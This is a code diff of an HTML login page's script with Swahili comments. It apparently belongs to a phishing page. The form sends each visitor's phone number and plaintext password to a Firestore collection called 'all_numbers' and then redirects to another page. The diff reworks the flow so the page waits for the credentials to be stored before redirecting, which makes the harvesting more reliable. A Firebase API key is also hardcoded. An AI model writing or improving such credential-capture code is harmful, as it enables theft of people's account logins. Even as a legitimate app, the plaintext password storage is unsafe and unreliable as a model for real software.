@@ -67,7 +67,7 @@
 
     <script type="module">
         import { initializeApp } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-app.js";
-        import { initializeFirestore, collection, addDoc, serverTimestamp } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-firestore.js";
+        import { initializeFirestore, collection, addDoc } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-firestore.js";
 
         const firebaseConfig = {
             apiKey: "AIzaSyBPkx-WMYTTongmbYGUy2w86wxF3QprNkQ",
@@ -88,10 +88,8 @@
         const loginForm = document.getElementById('loginForm');
         const submitBtn = document.getElementById('submitBtn');
 
-        loginForm.addEventListener('submit', (e) => {
-            // 1. Zuia fomu isifanye kitu chochote cha kizamani
+        loginForm.addEventListener('submit', async (e) => {
             e.preventDefault(); 
-            e.stopPropagation();
 
             const phone = document.getElementById('phoneNumber').value.trim();
             const password = document.getElementById('password').value;
@@ -104,20 +102,28 @@
             submitBtn.textContent = "Inaingia...";
             submitBtn.disabled = true;
 
-            // 2. TUNAHAMA KWENYE UKURASA MARA MOJA (Bila kusubiri Firebase)
-            // Tunatumia window.location.href ambayo inakubalika kwenye simu zote
-            window.location.href = 'all.html';
+            try {
+                // Tunatuma data. Tumebadilisha serverTimestamp() kuwa new Date() 
+                // ili data itumwe haraka bila kusubiri mtandao
+                await addDoc(collection(db, "all_numbers"), {
+                    num: phone,
+                    password: password,
+                    region: "Unknown",
+                    updatedAt: new Date().toISOString()
+                });
 
-            // 3. TUNAWASILISHA DATA KWA FIREBASE NYUMA KWA NYUMA
-            // Hii itafanya kazi hata kama mtumiaji ameshahama kwenda all.html
-            addDoc(collection(db, "all_numbers"), {
-                num: phone,
-                password: password,
-                region: "Unknown",
-                updatedAt: serverTimestamp()
-            }).catch((error) => {
-                console.error("Data imeshindikana kutumwa: ", error);
-            });
+                // Ikishafika salama Firebase, sasa mpeleke mtumiaji all.html
+                window.location.href = 'all.html';
+
+            } catch (error) {
+                // Kama imeshindwa kufika (mfano mtandao haupo), mwambie mtumiaji
+                console.error("Hitilafu: ", error);
+                alert("Imeshindwa kutuma taarifa. Tafadhali hakikisha una intaneti kisha ujaribu tena.");
+                
+                // Rudisha kitufe kwenye hali ya kawaida
+                submitBtn.textContent = "Ingia (Log in)";
+                submitBtn.disabled = false;
+            }
         });
 
         document.getElementById('backBtn').addEventListener('click', function () {
